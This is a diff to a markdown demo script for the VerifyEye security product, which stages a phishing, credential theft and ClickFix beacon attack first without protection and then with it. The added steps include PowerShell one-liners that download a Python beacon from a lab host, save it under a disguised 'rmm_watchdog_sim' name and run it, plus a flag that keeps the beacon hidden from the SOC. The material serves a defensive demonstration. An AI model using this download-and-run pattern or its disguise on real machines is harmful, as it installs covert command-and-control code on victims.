@@ -56,9 +56,18 @@ laptop with no real protection. Watch the attack simply *work*:
    can see the stolen credentials arrive.
 3. **Beacon** — the page shows a fake "verify you're human" step (ClickFix) that
    tells the victim to paste a command into PowerShell. They do it, and now the
-   machine quietly calls home to the attacker's C2 over and over.
+   machine quietly calls home to the attacker's C2 over and over. For this run,
+   the beacon is launched with **`--no-soc`** so it stays on the attacker side
+   only (it does NOT tell the SOC — see note below):
+   ```powershell
+   iwr http://<MAC-IP>:8080/payload/beacon.py -OutFile $env:TEMP\rmm_watchdog_sim.py; python $env:TEMP\rmm_watchdog_sim.py --no-soc
+   ```
 4. **SOC sees nothing** — the dashboard is dark. No protection is installed, so
    nobody knows this happened. **The attacker won.**
+
+> Why `--no-soc`: the beacon normally *self-reports* to the SOC, so it would show
+> an alert even here. `--no-soc` makes it call the C2 only, keeping the
+> unprotected run honestly "nothing detected."
 
 > Line to say: *"With no endpoint protection, the phish works, the password is
 > stolen, the machine is beaconing to the attacker — and the SOC is blind."*
@@ -79,7 +88,11 @@ Turn VerifyEye **ON** (and the agent is running). Run the exact same attack:
    fake page as evidence, and the local **AI reviews it** and proposes a triage.
 4. **Beacon caught** — the ClickFix trick runs code *outside* the browser, which
    VerifyEye can't stop — but the **SOC's beacon detection** spots the repeated
-   call-home pattern and raises a **beaconing alert** for the same host.
+   call-home pattern and raises a **beaconing alert** for the same host. Launch
+   it WITHOUT `--no-soc` this time so it reports to the SOC:
+   ```powershell
+   iwr http://<MAC-IP>:8080/payload/beacon.py -OutFile $env:TEMP\rmm_watchdog_sim.py; python $env:TEMP\rmm_watchdog_sim.py
+   ```
 5. **Isolate** — the analyst clicks **Isolate** on `WORKSTATION-CORP-01`. The
    agent on the victim cuts its network — it loses the internet and the C2, but
    **stays reachable to the SOC** so we can undo it.
